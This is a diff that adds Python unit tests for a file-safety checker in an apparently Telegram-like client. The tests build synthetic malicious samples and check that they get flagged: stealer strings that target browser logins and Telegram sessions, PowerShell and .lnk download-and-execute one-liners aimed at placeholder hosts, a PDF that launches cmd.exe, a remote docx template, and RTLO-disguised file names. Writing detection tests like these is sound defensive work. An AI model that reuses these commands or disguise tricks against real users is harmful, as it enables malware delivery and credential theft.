@@ -2067,5 +2067,192 @@ class RenamedFromDvoinik(unittest.TestCase):
             srv.server_close()
 
 
+def _fake_pe(*strings: str) -> bytes:
+    """Учебная «программа» для проверки: заголовок и строки, больше ничего."""
+    from yukogram import demo as _demo
+    return _demo._fake_pe(list(strings))
+
+
+def _zip(entries: dict, encrypted: bool = False) -> bytes:
+    import io
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w") as z:
+        for name, data in entries.items():
+            z.writestr(name, data)
+    raw = bytearray(buf.getvalue())
+    if encrypted:
+        for sig, at in ((b"PK\x03\x04", 6), (b"PK\x01\x02", 8)):
+            i = raw.find(sig)
+            while i >= 0:
+                raw[i + at] |= 0x01
+                i = raw.find(sig, i + 4)
+    return bytes(raw)
+
+
+class FileCheck(unittest.TestCase):
+    """Проверка файлов: что это и насколько опасно — по содержимому, а не по имени."""
+
+    def check(self, name: str, data: bytes, text: str = "", engines=None, origin=None) -> dict:
+        from yukogram import filecheck as fc
+        rep = fc.inspect(name, data, text=text)
+        found = fc.context_findings(text, rep["facts"]) + list(origin or [])
+        return {**fc.verdict(rep, engines, found), "facts": rep["facts"]}
+
+    def test_stealer_is_dangerous(self) -> None:
+        r = self.check("фото.scr", _fake_pe("Google\\Chrome\\User Data\\Default\\Login" + " Data", "Local State",
+                                            "Crypt" + "UnprotectData", "Telegram Desktop\\" + "tdata",
+                                            "https://api.tele" + "gram.org/bot1:x/send" + "Document?chat_id=1"))
+        self.assertEqual((r["status"], r["kind"]), ("danger", "stealer"))
+        self.assertTrue(any("tdata" in x["text"] for x in r["reasons"]))
+        self.assertEqual(r["facts"]["type"], "программа Windows")
+
+    def test_disguised_programs(self) -> None:
+        for name in ("photo.jpg", "договор.pdf.exe", "Invoice\u202egpj.exe", "скрин" + " " * 8 + ".exe"):
+            r = self.check(name, _fake_pe("hello"))
+            self.assertEqual(r["status"], "danger", name)
+
+    def test_plain_program_is_caution_not_danger(self) -> None:
+        r = self.check("setup.exe", _fake_pe("hello world"))
+        self.assertEqual(r["status"], "warn")
+        signed = self.check("setup.exe", _fake_pe("hello world"),
+                            engines=[{"engine": "signature", "title": "Подпись", "status": "valid", "signer": "Valve Corp."},
+                                     {"engine": "defender", "title": "Защитник Windows", "status": "clean"}])
+        self.assertEqual(signed["status"], "ok")
+        self.assertTrue(any("Valve" in x["text"] for x in signed["reasons"]))
+
+    def test_harmless_files(self) -> None:
+        self.assertEqual(self.check("отчёт.pdf", b"%PDF-1.7\n1 0 obj << >> endobj\n%%EOF")["status"], "ok")
+        self.assertEqual(self.check("закат.png", b"\x89PNG\r\n\x1a\n" + b"\0" * 64)["status"], "ok")
+        self.assertEqual(self.check("заметка.txt", "просто текст".encode())["status"], "ok")
+
+    def test_scripts_links_documents(self) -> None:
+        ps = b"(New-Object Net.WebClient).DownloadFile('http://x.example/a.exe', 'a.exe'); Start-Process a.exe"
+        r = self.check("update.ps1", ps)
+        self.assertEqual((r["status"], r["kind"]), ("danger", "downloader"))
+        self.assertEqual(self.check("счёт.pdf", b"%PDF-1.7\n<< /OpenAction << /S /Launch /F (cmd.exe) >> >>")["status"], "danger")
+        docx = _zip({"[Content_Types].xml": "<Types/>", "word/document.xml": "<w:document/>",
+                     "word/_rels/settings.xml.rels": '<Relationships><Relationship Type="x/attachedTemplate" '
+                                                     'Target="http://evil.example/t.dotm" TargetMode="External"/></Relationships>'})
+        self.assertEqual(self.check("резюме.docx", docx)["status"], "danger")
+        lnk = bytearray(b"L\0\0\0\x01\x14\x02\0\0\0\0\0\xc0\0\0\0\0\0\0\x46" + b"\0" * 56)
+        lnk[0x14:0x18] = (0x20 | 0x80).to_bytes(4, "little")
+        args = "-w hidden -nop -c iex(iwr http://x.example/a.ps1)"
+        lnk += len(args).to_bytes(2, "little") + args.encode("utf-16-le") + b"C:\\Windows\\System32\\cmd.exe"
+        r = self.check("Фото.lnk", bytes(lnk))
+        self.assertEqual(r["status"], "danger")
+        self.assertIn("ярлык", r["facts"]["type"])
+
+    def test_archives_and_android(self) -> None:
+        z = _zip({"Setup.exe": _fake_pe("x"), "readme.txt": "hi"}, encrypted=True)
+        r = self.check("чит_на_доту.zip", z, text="держите, пароль: 2026, антивирус ругается — отключите его")
+        self.assertEqual(r["status"], "danger")
+        self.assertTrue(r["facts"]["encrypted"])
+        self.assertTrue(any("отключить антивирус" in x["text"] for x in r["reasons"]))
+        apk = _zip({"AndroidManifest.xml": "".join("android.permission." + p for p in
+                                                   ("READ_SMS", "RECEIVE_SMS", "BIND_ACCESSIBILITY_SERVICE")).encode("utf-16-le")})
+        r = self.check("photo.apk", apk)
+        self.assertEqual((r["status"], r["kind"]), ("danger", "banker"))
+
+    def test_bait_words_match_whole_words(self) -> None:
+        from yukogram import filecheck as fc
+        self.assertEqual(fc.bait_in("отключите уведомления"), "")
+        self.assertEqual(fc.bait_in("Читы и моды FREE"), "чит")
+
+    def test_antivirus_verdict_names_the_threat(self) -> None:
+        from yukogram import filecheck as fc
+        r = self.check("doc.pdf", b"%PDF-1.7\n%%EOF",
+                       engines=[{"engine": "defender", "title": "Защитник Windows", "status": "detected",
+                                 "name": "Ransom:Win32/Demo.A"}])
+        self.assertEqual((r["status"], r["kind"]), ("danger", "ransomware"))
+        self.assertEqual(fc.kind_from_name("PWS:Win32/RedLine"), "stealer")
+        self.assertEqual(fc.kind_from_name("Backdoor:MSIL/AsyncRAT"), "rat")
+        self.assertEqual(fc.kind_from_name("Trojan:Win32/CoinMiner"), "miner")
+        removed = self.check("a.bin", b"\0" * 10, engines=[{"engine": "defender", "title": "Защитник Windows",
+                                                            "status": "removed"}])
+        self.assertEqual(removed["status"], "danger")
+
+    def test_virustotal_by_hash_only(self) -> None:
+        import io
+        from unittest import mock
+        from yukogram import filecheck as fc
+        body = {"data": {"attributes": {"last_analysis_stats": {"malicious": 41, "suspicious": 2, "undetected": 25,
+                                                                 "harmless": 0},
+                                        "popular_threat_classification": {"suggested_threat_label": "trojan.redline/stealer"}}}}
+
+        class Resp(io.BytesIO):
+            def __enter__(self):
+                return self
+
+            def __exit__(self, *a):
+                return False
+
+        seen = []
+
+        def fake_open(req, timeout=0, context=None):
+            seen.append(req.full_url)
+            return Resp(json.dumps(body).encode())
+
+        with mock.patch("urllib.request.urlopen", fake_open):
+            r = fc.virustotal("ab" * 32, "key")
+        self.assertEqual(r["status"], "detected")
+        self.assertIn("41 из 68", r["name"])
+        self.assertTrue(seen[0].endswith("/files/" + "ab" * 32), "уходит только хэш")
+        self.assertEqual(fc.kind_from_name(r["name"]), "stealer")
+
+    def test_store_keeps_results_by_message_and_document(self) -> None:
+        from yukogram import filecheck as fc
+        d = Path(tempfile.mkdtemp(prefix="yukogram-fc-"))
+        try:
+            st = fc.Checks(d / "fc.json")
+            st.put("tg:1:5", {"key": "tg:1:5", "t": 1, "status": "danger", "title": "Опасно", "name": "a.exe"}, "doc1")
+            again = fc.Checks(d / "fc.json")
+            self.assertEqual(again.get("tg:1:5")["status"], "danger")
+            self.assertEqual(again.by_doc("doc1")["key"], "tg:1:5")
+            self.assertEqual(again.recent()[0]["name"], "a.exe")
+        finally:
+            shutil.rmtree(d, ignore_errors=True)
+
+
+class FileCheckInChats(EngineCase):
+    async def test_manual_check_and_badges(self) -> None:
+        msgs = self.engine.tg._chats["102"]["msgs"]
+        m = next(x for x in msgs if x.get("media") == "file")
+        r = await self.engine.file_check("102", m["id"])
+        self.assertEqual((r["status"], r["kind"]), ("danger", "stealer"))
+        self.assertNotIn("content", r, "внутренности разбора наружу не отдаются")
+        self.assertTrue(any(x["label"] == "Прислал" for x in r["origin"]))
+        view = await self.engine.chat_view("102")
+        card = next(x for x in view["messages"] if x.get("media") == "file")
+        self.assertEqual(card["fc"]["status"], "danger")
+
+    async def test_new_file_is_checked_by_itself_and_warns(self) -> None:
+        from yukogram import demo as demo_mod
+        c = self.engine.tg._chats["101"]
+        msg = {"id": 990001, "out": False, "t": int(time.time()), "who": "Аня", "text": "смотри фотки)", "media": "file",
+               "emoji": "", "fwd": False, "sid": "101", **demo_mod._file_msg("фото_с_дачи.scr")}
+        c["msgs"].append(dict(msg))
+        await self.engine._on_message({"chat_id": "101", "name": "Аня", "kind": "private"}, dict(msg))
+        got = {}
+        for _ in range(200):
+            await asyncio.sleep(0.02)
+            while not self.q.empty():
+                e = self.q.get_nowait()
+                if e["type"] == "filecheck" and (e.get("badge") or {}).get("status") == "danger":
+                    got["fc"] = e
+                if e["type"] == "notify" and "Опасный файл" in e.get("title", ""):
+                    got["notify"] = e
+            if len(got) == 2:
+                break
+        self.assertIn("fc", got, "файл проверился сам")
+        self.assertIn("notify", got, "об опасном файле пришло уведомление")
+
+    async def test_dropped_file_and_history(self) -> None:
+        r = await self.engine.file_check_bytes("отчёт.pdf", b"%PDF-1.7\n%%EOF")
+        self.assertEqual(r["status"], "ok")
+        hist = self.engine.file_check_history()["items"]
+        self.assertTrue(any(x["key"] == r["key"] for x in hist))
+        self.assertEqual(self.engine.file_check_get(r["key"])["name"], "отчёт.pdf")
+
+
 if __name__ == "__main__":
     unittest.main()
